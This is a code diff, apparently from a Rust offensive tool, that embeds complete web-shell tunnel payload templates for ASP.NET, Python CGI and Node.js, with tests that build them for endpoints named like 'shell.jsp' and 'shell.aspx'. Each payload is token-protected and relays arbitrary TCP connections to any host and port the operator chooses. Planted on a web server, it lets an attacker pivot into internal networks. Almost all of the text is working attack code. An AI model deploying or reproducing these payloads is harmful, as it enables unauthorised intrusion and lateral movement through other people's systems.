+                    if (got == 0) {
+                        DswEnc(pending, st.Tid, 5, st.Sid, st.Seq++, null);
+                        st.TargetFin = true;
+                    } else if (got > 0) {
+                        st.SendWindow -= got;
+                        byte[] chunk = new byte[got];
+                        Array.Copy(rbuf, chunk, got);
+                        DswEnc(pending, st.Tid, 3, st.Sid, st.Seq++, chunk);
+                    }
+                } catch (SocketException se) {
+                    if (se.SocketErrorCode != SocketError.WouldBlock) {
+                        DswEnc(pending, st.Tid, 6, st.Sid, 0, null);
+                        st.Close();
+                        streams.Remove(sid);
+                        continue;
+                    }
+                }
+            }
+            if (st.TargetFin && st.ClientFin && st.Out.Length == 0) {
+                st.Close();
+                streams.Remove(sid);
+            }
+        }
+        if (pending.Count > 0) {
+            Response.BinaryWrite(pending.ToArray());
+            Response.Flush();
+        }
+        if (sawOpen && streams.Count == 0) break;
+        Thread.Sleep(10);
+    }
+    foreach (KeyValuePair<int, DswStream> kv in streams) kv.Value.Close();
+    Response.Flush();
+}
+</script><% DswProcess(); %>"###;
+
+const PYTHON_TUNNEL_TEMPLATE: &str = r###"#!/usr/bin/env python3
+import sys, os, json, time, socket, select, struct, hashlib, hmac, tempfile, ipaddress, fcntl
+from urllib.parse import parse_qs
+
+HASH = "__TOKEN_HASH__"
+MAX_FRAME = 16384
+INIT_WIN = 262144
+QUEUE = os.path.join(tempfile.gettempdir(), "dsw_t_" + HASH[:24])
+STOP = QUEUE + ".stop"
+
+def q_write(data):
+    try:
+        with open(QUEUE, "a+b") as f:
+            fcntl.flock(f, fcntl.LOCK_EX)
+            f.seek(0, os.SEEK_END)
+            f.write(data)
+            f.flush()
+            fcntl.flock(f, fcntl.LOCK_UN)
+        return True
+    except OSError:
+        return False
+
+def q_take():
+    try:
+        with open(QUEUE, "a+b") as f:
+            fcntl.flock(f, fcntl.LOCK_EX)
+            f.seek(0)
+            data = f.read()
+            f.seek(0)
+            f.truncate(0)
+            f.flush()
+            fcntl.flock(f, fcntl.LOCK_UN)
+            return data
+    except OSError:
+        return b""
+
+def headers(ctype, status=None):
+    hdr = ""
+    if status:
+        hdr += "Status: " + status + "\r\n"
+    hdr += "Content-Type: " + ctype + "\r\nCache-Control: no-store\r\nX-Accel-Buffering: no\r\n\r\n"
+    sys.stdout.buffer.write(hdr.encode("utf-8"))
+    sys.stdout.buffer.flush()
+
+def send_json(obj):
+    headers("application/json")
+    sys.stdout.buffer.write(json.dumps(obj).encode("utf-8"))
+    sys.stdout.buffer.flush()
+
+def enc(tid, typ, sid, seq, payload=b""):
+    return b"\x01" + bytes((typ, 0, 0)) + tid + struct.pack(">III", sid, seq, len(payload)) + payload
+
+def read_body():
+    try:
+        length = int(os.environ.get("CONTENT_LENGTH", "0") or "0")
+    except ValueError:
+        length = 0
+    if length <= 0:
+        return b""
+    return sys.stdin.buffer.read(length)
+
+def do_pull(params):
+    try:
+        os.unlink(STOP)
+    except OSError:
+        pass
+    try:
+        max_ms = int(params.get("max_ms", ["15000"])[0])
+    except ValueError:
+        max_ms = 15000
+    max_ms = max(200, min(30000, max_ms))
+    headers("application/octet-stream")
+    out = sys.stdout.buffer
+    deadline = time.monotonic() + max_ms / 1000.0
+    streams = {}
+    inbuf = b""
+    saw_open = False
+    while time.monotonic() < deadline:
+        if os.path.exists(STOP):
+            break
+        data = q_take()
+        if inbuf:
+            data = inbuf + data
+            inbuf = b""
+        off = 0
+        total = len(data)
+        pending = []
+        while total - off >= 24:
+            if data[off] != 1:
+                off = total
+                break
+            typ = data[off + 1]
+            tid = data[off + 4:off + 12]
+            sid, seq, plen = struct.unpack(">III", data[off + 12:off + 24])
+            if plen > 65536 or off + 24 + plen > total:
+                break
+            payload = data[off + 24:off + 24 + plen]
+            off += 24 + plen
+            if typ == 7:
+                pending.append(enc(tid, 7, 0, 0))
+                continue
+            if typ == 1:
+                saw_open = True
+                if sid in streams or plen < 4:
+                    pending.append(enc(tid, 6, sid, 0))
+                    continue
+                pw = struct.unpack(">I", payload[:4])[0]
+                target = payload[4:].decode("utf-8", "replace").strip()
+                if not target or any(c.isspace() or ord(c) < 32 for c in target):
+                    pending.append(enc(tid, 6, sid, 0))
+                    continue
+                try:
+                    if target.startswith("["):
+                        end = target.index("]")
+                        host = target[1:end]
+                        port = int(target[end + 2:])
+                    else:
+                        host, port_text = target.rsplit(":", 1)
+                        port = int(port_text)
+                    if not host or port <= 0 or port > 65535:
+                        raise ValueError()
+                    sock = socket.create_connection((host, port), timeout=5.0)
+                    sock.setblocking(False)
+                except (OSError, ValueError):
+                    pending.append(enc(tid, 6, sid, 0))
+                    continue
+                streams[sid] = {
+                    "sock": sock, "tid": tid, "seq": 0, "send_window": pw,
+                    "recv_window": INIT_WIN, "acked": 0, "out": bytearray(),
+                    "client_fin": False, "target_fin": False, "shut": False,
+                }
+                pending.append(enc(tid, 2, sid, 0, struct.pack(">I", INIT_WIN)))
+                continue
+            st = streams.get(sid)
+            if st is None:
+                continue
+            if typ == 3:
+                st["recv_window"] -= plen
+                st["out"].extend(payload)
+            elif typ == 4 and plen == 4:
+                st["send_window"] += struct.unpack(">I", payload)[0]
+            elif typ == 5:
+                st["client_fin"] = True
+            elif typ == 6:
+                try:
+                    st["sock"].close()
+                except OSError:
+                    pass
+                del streams[sid]
+        if off < total:
+            inbuf = data[off:]
+        read_list = []
+        for sid in list(streams.keys()):
+            st = streams[sid]
+            if st["out"]:
+                try:
+                    sent = st["sock"].send(st["out"])
+                    if sent > 0:
+                        del st["out"][:sent]
+                        st["acked"] += sent
+                        if st["acked"] >= INIT_WIN // 2:
+                            delta = st["acked"]
+                            st["acked"] = 0
+                            st["recv_window"] += delta
+                            pending.append(enc(st["tid"], 4, sid, 0, struct.pack(">I", delta)))
+                except (BlockingIOError, InterruptedError):
+                    pass
+                except OSError:
+                    pending.append(enc(st["tid"], 6, sid, 0))
+                    try:
+                        st["sock"].close()
+                    except OSError:
+                        pass
+                    del streams[sid]
+                    continue
+            if st["client_fin"] and not st["out"] and not st["shut"]:
+                try:
+                    st["sock"].shutdown(socket.SHUT_WR)
+                except OSError:
+                    pass
+                st["shut"] = True
+            if not st["target_fin"] and st["send_window"] > 0:
+                read_list.append(sid)
+        if read_list:
+            socks = [streams[sid]["sock"] for sid in read_list]
+            try:
+                readable, _, _ = select.select(socks, [], [], 0.01)
+            except (OSError, ValueError):
+                readable = []
+            for sid in read_list:
+                if sid not in streams:
+                    continue
+                st = streams[sid]
+                if st["sock"] not in readable:
+                    continue
+                try:
+                    want = int(min(MAX_FRAME, st["send_window"]))
+                    chunk = st["sock"].recv(want)
+                except (BlockingIOError, InterruptedError):
+                    continue
+                except OSError:
+                    pending.append(enc(st["tid"], 6, sid, 0))
+                    try:
+                        st["sock"].close()
+                    except OSError:
+                        pass
+                    del streams[sid]
+                    continue
+                if chunk == b"":
+                    pending.append(enc(st["tid"], 5, sid, st["seq"]))
+                    st["seq"] += 1
+                    st["target_fin"] = True
+                elif chunk:
+                    st["send_window"] -= len(chunk)
+                    pending.append(enc(st["tid"], 3, sid, st["seq"], chunk))
+                    st["seq"] += 1
+        else:
+            time.sleep(0.015)
+        for sid in [k for k, v in streams.items() if v["target_fin"] and v["client_fin"] and not v["out"]]:
+            try:
+                streams[sid]["sock"].close()
+            except OSError:
+                pass
+            del streams[sid]
+        if pending:
+            out.write(b"".join(pending))
+            out.flush()
+        if saw_open and not streams:
+            break
+    for st in streams.values():
+        try:
+            st["sock"].close()
+        except OSError:
+            pass
+
+def main():
+    token = os.environ.get("HTTP_X_DSW_TUNNEL_TOKEN", "")
+    if not token or not hmac.compare_digest(hashlib.sha256(token.encode("utf-8")).hexdigest(), HASH):
+        headers("text/plain", "403 Forbidden")
+        sys.stdout.buffer.write(b"AUTH_FAIL")
+        sys.stdout.buffer.flush()
+        return
+    params = parse_qs(os.environ.get("QUERY_STRING", ""))
+    op = params.get("op", ["ping"])[0]
+    method = os.environ.get("REQUEST_METHOD", "GET")
+    if op == "ping":
+        send_json({"ok": True, "runtime": "python", "version": sys.version.split()[0]})
+    elif op == "start":
+        send_json({"ok": False, "error": "persistent daemon unavailable"})
+    elif op == "resolve":
+        host = params.get("host", [""])[0].strip()
+        if not host or len(host) > 253 or any(c.isspace() or ord(c) < 32 for c in host):
+            send_json({"ok": False, "error": "bad host"})
+            return
+        ips = []
+        try:
+            ipaddress.ip_address(host)
+            ips.append(host)
+        except ValueError:
+            try:
+                for item in socket.getaddrinfo(host, None, type=socket.SOCK_STREAM):
+                    ip = item[4][0]
+                    if ip not in ips:
+                        ips.append(ip)
+            except OSError:
+                pass
+        send_json({"ok": True, "ips": ips})
+    elif op == "probe_stream":
+        headers("application/octet-stream")
+        sys.stdout.buffer.write(b"DSW_PROBE:0\n")
+        sys.stdout.buffer.flush()
+        time.sleep(0.15)
+        sys.stdout.buffer.write(b"DSW_PROBE:1\n")
+        sys.stdout.buffer.flush()
+    elif op == "push":
+        if method != "POST":
+            send_json({"ok": False, "error": "POST required"})
+            return
+        body = read_body()
+        if len(body) > 1048576:
+            send_json({"ok": False, "error": "too large"})
+            return
+        ok = q_write(body)
+        send_json({"ok": ok, "bytes": len(body)})
+    elif op == "stop":
+        try:
+            with open(STOP, "wb") as f:
+                f.write(b"1")
+        except OSError:
+            pass
+        send_json({"ok": True})
+    elif op == "destroy":
+        for path in (QUEUE, STOP):
+            try:
+                os.unlink(path)
+            except OSError:
+                pass
+        send_json({"ok": True})
+    elif op == "pull":
+        do_pull(params)
+    else:
+        headers("text/plain", "400 Bad Request")
+        sys.stdout.buffer.write(b"BAD_OP")
+        sys.stdout.buffer.flush()
+
+try:
+    main()
+except Exception:
+    pass
+"###;
+
+const NODE_TUNNEL_TEMPLATE: &str = r###"#!/usr/bin/env node
+'use strict';
+const http = require('http');
+const fs = require('fs');
+const os = require('os');
+const path = require('path');
+const net = require('net');
+const dns = require('dns');
+const crypto = require('crypto');
+
+const HASH = "__TOKEN_HASH__";
+const MAX_FRAME = 16384;
+const INIT_WIN = 262144;
+const MAX_PUSH = 1048576;
+const QUEUE = path.join(os.tmpdir(), "dsw_t_" + HASH.slice(0, 24));
+const STOP = QUEUE + ".stop";
+const LOCK = QUEUE + ".lock";
+
+function sleep(ms) { return new Promise((resolve) => setTimeout(resolve, ms)); }
+function syncSleep(ms) {
+  try { Atomics.wait(new Int32Array(new SharedArrayBuffer(4)), 0, 0, ms); } catch (e) {}
+}
+function withLock(fn) {
+  const deadline = Date.now() + 2000;
+  for (;;) {
+    try { fs.mkdirSync(LOCK); break; }
+    catch (e) {
+      if (e.code !== "EEXIST") break;
+      if (Date.now() > deadline) { try { fs.rmdirSync(LOCK); } catch (_) {} }
+      syncSleep(2);
+    }
+  }
+  try { return fn(); } finally { try { fs.rmdirSync(LOCK); } catch (e) {} }
+}
+function qWrite(data) { withLock(() => fs.appendFileSync(QUEUE, data)); }
+function qTake() {
+  return withLock(() => {
+    let data = Buffer.alloc(0);
+    try { data = fs.readFileSync(QUEUE); } catch (e) {}
+    try { fs.truncateSync(QUEUE, 0); } catch (e) {}
+    return data;
+  });
+}
+function enc(tid, typ, sid, seq, payload) {
+  const p = payload || Buffer.alloc(0);
+  const b = Buffer.alloc(24 + p.length);
+  b[0] = 1; b[1] = typ; b[2] = 0; b[3] = 0;
+  tid.copy(b, 4);
+  b.writeUInt32BE(sid >>> 0, 12);
+  b.writeUInt32BE(seq >>> 0, 16);
+  b.writeUInt32BE(p.length, 20);
+  p.copy(b, 24);
+  return b;
+}
+function u32(value) {
+  const b = Buffer.alloc(4);
+  b.writeUInt32BE(value >>> 0, 0);
+  return b;
+}
+function parseFrames(buf) {
+  const frames = [];
+  let off = 0;
+  while (buf.length - off >= 24) {
+    if (buf[off] !== 1) { off = buf.length; break; }
+    const typ = buf[off + 1];
+    const tid = Buffer.from(buf.subarray(off + 4, off + 12));
+    const sid = buf.readUInt32BE(off + 12);
+    const seq = buf.readUInt32BE(off + 16);
+    const plen = buf.readUInt32BE(off + 20);
+    if (plen > 65536 || off + 24 + plen > buf.length) break;
+    const payload = Buffer.from(buf.subarray(off + 24, off + 24 + plen));
+    off += 24 + plen;
+    frames.push({ typ, tid, sid, seq, payload });
+  }
+  return { frames, rest: buf.subarray(off) };
+}
+function authOk(token) {
+  if (!token) return false;
+  const got = Buffer.from(crypto.createHash("sha256").update(String(token), "utf8").digest("hex"));
+  const exp = Buffer.from(HASH);
+  return got.length === exp.length && crypto.timingSafeEqual(got, exp);
+}
+function cgiOut() {
+  let started = false;
+  return {
+    start(type, status) {
+      if (started) return;
+      started = true;
+      let h = "";
+      if (status) h += "Status: " + status + "\r\n";
+      h += "Content-Type: " + type + "\r\nCache-Control: no-store\r\nX-Accel-Buffering: no\r\n\r\n";
+      fs.writeSync(1, h);
+    },
+    write(buf) {
+      if (!started) this.start("application/octet-stream");
+      const b = Buffer.isBuffer(buf) ? buf : Buffer.from(String(buf));
+      if (b.length) fs.writeSync(1, b);
+    },
+    end() {},
+  };
+}
+function httpOut(res) {
+  let started = false;
+  return {
+    start(type, status) {
+      if (started) return;
+      started = true;
+      const code = status ? parseInt(String(status), 10) || 200 : 200;
+      res.writeHead(code, {
+        "Content-Type": type,
+        "Cache-Control": "no-store",
+        "X-Accel-Buffering": "no",
+      });
+      res.flushHeaders();
+    },
+    write(buf) {
+      if (!started) this.start("application/octet-stream");
+      res.write(buf);
+    },
+    end() { res.end(); },
+  };
+}
+function sendJson(out, obj, status) {
+  out.start("application/json", status || null);
+  out.write(Buffer.from(JSON.stringify(obj)));
+  out.end();
+}
+
+async function doPull(params, out) {
+  try { fs.unlinkSync(STOP); } catch (e) {}
+  let maxMs = parseInt(params.get("max_ms") || "15000", 10);
+  if (!Number.isFinite(maxMs)) maxMs = 15000;
+  maxMs = Math.max(200, Math.min(30000, maxMs));
+  out.start("application/octet-stream");
+  const deadline = Date.now() + maxMs;
+  const streams = new Map();
+  let inbuf = Buffer.alloc(0);
+  let sawOpen = false;
+  const emit = (tid, typ, sid, seq, payload) => {
+    try { out.write(enc(tid, typ, sid, seq, payload)); } catch (e) {}
+  };
+  const streamFail = (st) => {
+    if (st.failed) return;
+    st.failed = true;
+    try { st.sock.destroy(); } catch (e) {}
+    if (streams.get(st.sid) === st) streams.delete(st.sid);
+    emit(st.tid, 6, st.sid, 0);
+  };
+  const streamFlush = (st) => {
+    if (st.failed || !st.connected) return;
+    if (st.outQueue.length > 0) {
+      const chunk = st.outQueue;
+      st.outQueue = Buffer.alloc(0);
+      try {
+        st.sock.write(chunk, () => {
+          if (st.failed) return;
+          st.acked += chunk.length;
+          if (st.acked >= INIT_WIN / 2) {
+            const delta = st.acked;
+            st.acked = 0;
+            emit(st.tid, 4, st.sid, 0, u32(delta));
+          }
+        });
+      } catch (e) { streamFail(st); return; }
+    }
+    if (st.clientFin && !st.shut && st.outQueue.length === 0) {
+      st.shut = true;
+      try { st.sock.end(); } catch (e) {}
+    }
+  };
+  const streamPump = (st) => {
+    if (st.failed) return;
+    while (st.pending.length > 0 && st.sendWindow > 0) {
+      const head = st.pending[0];
+      const take = Math.min(head.length, MAX_FRAME, st.sendWindow);
+      const piece = head.subarray(0, take);
+      st.sendWindow -= take;
+      emit(st.tid, 3, st.sid, st.seq++, piece);
+      if (take === head.length) st.pending.shift();
+      else st.pending[0] = head.subarray(take);
+    }
+    if (st.pending.length > 0 || st.sendWindow <= 0) {
+      if (!st.paused) { st.paused = true; try { st.sock.pause(); } catch (e) {} }
+    } else if (st.paused) {
+      st.paused = false;
+      try { st.sock.resume(); } catch (e) {}
+    }
+  };
+  while (Date.now() < deadline) {
+    if (fs.existsSync(STOP)) break;
+    const parsed = parseFrames(Buffer.concat([inbuf, qTake()]));
+    inbuf = parsed.rest;
+    for (const f of parsed.frames) {
+      if (f.typ === 7) { emit(f.tid, 7, 0, 0); continue; }
+      if (f.typ === 1) {
+        sawOpen = true;
+        if (streams.has(f.sid) || f.payload.length < 4) {
+          emit(f.tid, 6, f.sid, 0);
+          continue;
+        }
+        const pw = f.payload.readUInt32BE(0);
+        const target = f.payload.subarray(4).toString("utf8").trim();
+        if (!target || /[\s\x00-\x1f]/.test(target)) {
+          emit(f.tid, 6, f.sid, 0);
+          continue;
+        }
+        let host = "";
+        let port = 0;
+        if (target.startsWith("[")) {
+          const end = target.indexOf("]");
+          if (end > 0) {
+            host = target.slice(1, end);
+            port = parseInt(target.slice(end + 2), 10);
+          }
+        } else {
+          const idx = target.lastIndexOf(":");
+          if (idx > 0) {
+            host = target.slice(0, idx);
+            port = parseInt(target.slice(idx + 1), 10);
+          }
+        }
+        if (!host || !Number.isInteger(port) || port <= 0 || port > 65535) {
+          emit(f.tid, 6, f.sid, 0);
+          continue;
+        }
+        const sock = net.connect({ host, port });
+        sock.setNoDelay(true);
+        const st = {
+          sock, tid: f.tid, sid: f.sid, seq: 0, sendWindow: pw,
+          outQueue: Buffer.alloc(0), pending: [], clientFin: false,
+          targetFin: false, shut: false, connected: false, failed: false,
+          paused: false, acked: 0,
+        };
+        sock.on("connect", () => {
+          if (st.failed) return;
+          st.connected = true;
+          emit(st.tid, 2, st.sid, 0, u32(INIT_WIN));
+          streamFlush(st);
+        });
+        sock.on("data", (chunk) => {
+          if (st.failed) return;
+          st.pending.push(Buffer.from(chunk));
+          streamPump(st);
+        });
+        sock.on("end", () => {
+          if (st.failed || st.targetFin) return;
+          st.targetFin = true;
+          emit(st.tid, 5, st.sid, st.seq++);
+        });
+        sock.on("close", () => {
+          if (st.failed) return;
+          if (!st.targetFin) {
+            st.targetFin = true;
+            emit(st.tid, 5, st.sid, st.seq++);
+          }
+          st.failed = true;
+          if (streams.get(st.sid) === st) streams.delete(st.sid);
+        });
+        sock.on("error", () => streamFail(st));
+        streams.set(f.sid, st);
+        continue;
+      }
+      const st = streams.get(f.sid);
+      if (!st || st.failed) continue;
+      if (f.typ === 3) {
+        st.outQueue = Buffer.concat([st.outQueue, f.payload]);
+        streamFlush(st);
+      } else if (f.typ === 4 && f.payload.length === 4) {
+        st.sendWindow += f.payload.readUInt32BE(0);
+        streamPump(st);
+      } else if (f.typ === 5) {
+        st.clientFin = true;
+        if (st.connected && st.outQueue.length === 0 && !st.shut) {
+          st.shut = true;
+          try { st.sock.end(); } catch (e) {}
+        }
+      } else if (f.typ === 6) {
+        st.failed = true;
+        try { st.sock.destroy(); } catch (e) {}
+        streams.delete(f.sid);
+      }
+    }
+    if (sawOpen && streams.size === 0) break;
+    await sleep(15);
+  }
+  for (const st of streams.values()) {
+    st.failed = true;
+    try { st.sock.destroy(); } catch (e) {}
+  }
+  out.end();
+}
+
+async function handle(method, params, token, readBody, out) {
+  if (!authOk(token)) {
+    out.start("text/plain", "403 Forbidden");
+    out.write(Buffer.from("AUTH_FAIL"));
+    out.end();
+    return;
+  }
+  const op = params.get("op") || "ping";
+  if (op === "ping") {
+    sendJson(out, { ok: true, runtime: "node", version: process.version });
+    return;
+  }
+  if (op === "start") {
+    sendJson(out, { ok: false, error: "persistent daemon unavailable" });
+    return;
+  }
+  if (op === "resolve") {
+    const host = (params.get("host") || "").trim();
+    if (!host || host.length > 253 || /[\s\x00-\x1f]/.test(host)) {
+      sendJson(out, { ok: false, error: "bad host" });
+      return;
+    }
+    const ips = [];
+    if (net.isIP(host)) ips.push(host);
+    else {
+      try {
+        const list = await dns.promises.lookup(host, { all: true, verbatim: true });
+        for (const item of list) if (!ips.includes(item.address)) ips.push(item.address);
+      } catch (e) {}
+    }
+    sendJson(out, { ok: true, ips });
+    return;
+  }
+  if (op === "probe_stream") {
+    out.start("application/octet-stream");
+    out.write(Buffer.from("DSW_PROBE:0\n"));
+    await sleep(150);
+    out.write(Buffer.from("DSW_PROBE:1\n"));
+    out.end();
+    return;
+  }
+  if (op === "push") {
+    if (method !== "POST") {
+      sendJson(out, { ok: false, error: "POST required" });
+      return;
+    }
+    const body = await readBody();
+    if (body.length > MAX_PUSH) {
+      sendJson(out, { ok: false, error: "too large" });
+      return;
+    }
+    let ok = true;
+    try { qWrite(body); } catch (e) { ok = false; }
+    sendJson(out, { ok, bytes: body.length });
+    return;
+  }
+  if (op === "stop") {
+    try { fs.writeFileSync(STOP, "1"); } catch (e) {}
+    sendJson(out, { ok: true });
+    return;
+  }
+  if (op === "destroy") {
+    for (const p of [QUEUE, STOP]) { try { fs.rmSync(p, { force: true }); } catch (e) {} }
+    try { fs.rmdirSync(LOCK); } catch (e) {}
+    sendJson(out, { ok: true });
+    return;
+  }
+  if (op === "pull") {
+    await doPull(params, out);
+    return;
+  }
+  out.start("text/plain", "400 Bad Request");
+  out.write(Buffer.from("BAD_OP"));
+  out.end();
+}
+
+function readCgiBody() {
+  let length = 0;
+  try { length = parseInt(process.env.CONTENT_LENGTH || "0", 10) || 0; } catch (e) {}
+  if (length <= 0) return Promise.resolve(Buffer.alloc(0));
+  const buf = Buffer.alloc(length);
+  let off = 0;
+  while (off < length) {
+    try {
+      const n = fs.readSync(0, buf, off, length - off, null);
+      if (n <= 0) break;
+      off += n;
+    } catch (e) {
+      if (e.code === "EAGAIN") { syncSleep(2); continue; }
+      break;
+    }
+  }
+  return Promise.resolve(buf.subarray(0, off));
+}
+
+async function runCgi() {
+  const out = cgiOut();
+  const token = process.env.HTTP_X_DSW_TUNNEL_TOKEN || "";
+  const params = new URLSearchParams(process.env.QUERY_STRING || "");
+  const method = process.env.REQUEST_METHOD || "GET";
+  try { await handle(method, params, token, readCgiBody, out); } catch (e) {}
+}
+
+function runServer() {
+  const port = Number(process.env.PORT || process.argv[2] || 8000);
+  const server = http.createServer((req, res) => {
+    const out = httpOut(res);
+    const params = new URL(req.url || "/", "http://localhost").searchParams;
+    const token = req.headers["x-dsw-tunnel-token"] || "";
+    const readBody = () => new Promise((resolve) => {
+      const chunks = [];
+      let size = 0;
+      let tooBig = false;
+      req.on("data", (chunk) => {
+        size += chunk.length;
+        if (size > MAX_PUSH) tooBig = true;
+        else chunks.push(chunk);
+      });
+      req.on("end", () => resolve(tooBig ? Buffer.alloc(MAX_PUSH + 1) : Buffer.concat(chunks)));
+      req.on("error", () => resolve(Buffer.concat(chunks)));
+    });
+    void handle(req.method || "GET", params, String(token), readBody, out)
+      .catch(() => { try { out.end(); } catch (e) {} });
+  });
+  server.listen(port, "0.0.0.0", () => {});
+}
+
+if (process.env.REQUEST_METHOD) {
+  void runCgi();
+} else {
+  runServer();
+}
+"###;
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn runtime_detection_and_extensions() {
+        assert_eq!(
+            TunnelRuntime::from_protocol_id("builtin.php.v1"),
+            Some(TunnelRuntime::Php)
+        );
+        assert_eq!(
+            TunnelRuntime::from_protocol_id("builtin.jsp.v1"),
+            Some(TunnelRuntime::Jsp)
+        );
+        assert_eq!(
+            TunnelRuntime::from_protocol_id("builtin.aspnet.v1"),
+            Some(TunnelRuntime::AspNet)
+        );
+        assert_eq!(
+            TunnelRuntime::from_protocol_id("builtin.python.v1"),
+            Some(TunnelRuntime::Python)
+        );
+        assert_eq!(
+            TunnelRuntime::from_protocol_id("builtin.node.v1"),
+            Some(TunnelRuntime::Node)
+        );
+        assert_eq!(TunnelRuntime::from_protocol_id("builtin.asp.v1"), None);
+        assert_eq!(
+            TunnelRuntime::from_endpoint("http://x/a/shell.JSP?x=1"),
+            Some(TunnelRuntime::Jsp)
+        );
+        assert_eq!(
+            TunnelRuntime::from_endpoint("http://x/a/shell.aspx"),
+            Some(TunnelRuntime::AspNet)
+        );
+        assert_eq!(
+            TunnelRuntime::from_endpoint("http://x/a/shell.py"),
+            Some(TunnelRuntime::Python)
+        );
+        assert_eq!(
+            TunnelRuntime::from_endpoint("http://x/a/shell.js"),
+            Some(TunnelRuntime::Node)
+        );
+        assert_eq!(TunnelRuntime::Jsp.extension(), "jsp");
+        assert_eq!(TunnelRuntime::AspNet.extension(), "aspx");
+        assert_eq!(TunnelRuntime::Python.extension(), "py");
+        assert_eq!(TunnelRuntime::Node.extension(), "js");
+    }
+
+    #[test]
+    fn payloads_embed_hash_and_not_placeholder() {
+        let hash = "a".repeat(64);
+        for runtime in [
+            TunnelRuntime::Jsp,
+            TunnelRuntime::AspNet,
+            TunnelRuntime::Python,
+            TunnelRuntime::Node,
+        ] {
+            let payload = build_payload(runtime, &hash).expect("payload");
+            assert!(payload.contains(&hash));
+            assert!(!payload.contains("__TOKEN_HASH__"));
+            assert!(payload.contains("probe_stream"));
+            assert!(payload.contains("DSW_PROBE:0"));
+            assert!(payload.contains("persistent daemon unavailable"));
+        }
+        assert!(build_payload(TunnelRuntime::Php, &hash).is_none());
+        let jsp = build_payload(TunnelRuntime::Jsp, &hash).unwrap();
+        assert!(jsp.contains("SocketChannel") && jsp.contains("ServletOutputStream"));
+        let aspx = build_payload(TunnelRuntime::AspNet, &hash).unwrap();
+        assert!(aspx.contains("System.Net.Sockets") && aspx.contains("Response.BinaryWrite"));
+        assert!(!jsp.contains("<%=") && jsp.ends_with("%>"));
+        assert!(aspx.starts_with("<%@ Page"));
+    }
+}
